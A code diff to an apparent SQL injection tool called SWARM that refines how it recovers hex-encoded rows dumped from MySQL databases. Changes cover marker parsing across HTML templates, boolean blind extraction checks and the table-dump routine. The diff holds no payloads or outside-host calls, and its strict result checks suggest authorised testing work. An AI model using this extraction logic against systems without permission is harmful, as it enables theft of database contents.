@@ -1323,6 +1323,32 @@ def _mysql_metadata_value(
     return _extract_marker_value(observation, marker, submitted_value)
 
 
+def _mysql_dump_result_value(
+    observation: ScannerObservation, submitted_value: str,
+) -> str | None:
+    """Extract dump markers even when HTML templates split them across elements."""
+    if not 200 <= observation.status_code < 300:
+        return None
+    from html import unescape
+
+    body = unescape(observation.body.decode("utf-8", errors="replace"))
+    if _body_has_sql_error(body):
+        return None
+    body = _strip_reflected_value(body, submitted_value)
+    matches = re.findall(
+        r"SWARM_DUMP_BEGIN:(.*?):SWARM_DUMP_END", body, re.I | re.S
+    )
+    if len(matches) != 1:
+        return None
+    value = unescape(re.sub(r"<[^>]*>", "", matches[0]))
+    value = "".join(value.split())
+    if value == "NO_ROW":
+        return value
+    if not re.fullmatch(r"(?:[0-9a-fA-F]{2})+", value) or len(value) > 8192:
+        return None
+    return value
+
+
 def _mysql_database_result_value(
     observation: ScannerObservation, submitted_value: str,
 ) -> str | None:
@@ -1726,8 +1752,15 @@ def _mysql_boolean_scalar_extractor(
 
     def twice(predicate: str) -> bool:
         first, second = predicate_result(predicate), predicate_result(predicate)
-        if first is None or first != second:
-            raise ValueError("Boolean dump predicate was not repeatable.")
+        if first is None or second is None:
+            raise ValueError(
+                "Boolean dump predicate produced a response outside both verified "
+                "TRUE/FALSE classes. SWARM will not guess the predicate result."
+            )
+        if first != second:
+            raise ValueError(
+                "Boolean dump predicate returned conflicting TRUE/FALSE classes on repetition."
+            )
         return first
 
     def extract(expression: str, max_length: int) -> str:
@@ -2019,15 +2052,15 @@ def dump_mysql_table_data(
         for repetition in (1, 2):
             observation = request(_make_url(url, parameter, value))
             report(value, offset * 2 + repetition, observation)
-            raw = _mysql_metadata_value(observation, "SWARM_DUMP_BEGIN:", value)
-            if raw is None or ":SWARM_DUMP_END" not in raw:
-                raise ValueError("Selected data could not be extracted; result is inconclusive.")
-            encoded = raw.split(":SWARM_DUMP_END", 1)[0]
+            encoded = _mysql_dump_result_value(observation, value)
+            if encoded is None:
+                raise ValueError(
+                    "Selected data marker was not recovered from the rendered response; "
+                    "the response may be filtered, split by the HTML template, or rejected by the database."
+                )
             if encoded == "NO_ROW":
                 repeated_rows.append(None)
                 continue
-            if not re.fullmatch(r"(?:[0-9a-fA-F]{2})+", encoded) or len(encoded) > 8192:
-                raise ValueError("Dump row exceeded the safe decoding limit or was malformed.")
             try:
                 fields = bytes.fromhex(encoded).decode("utf-8").split("\x1f")
             except (ValueError, UnicodeDecodeError) as exc:
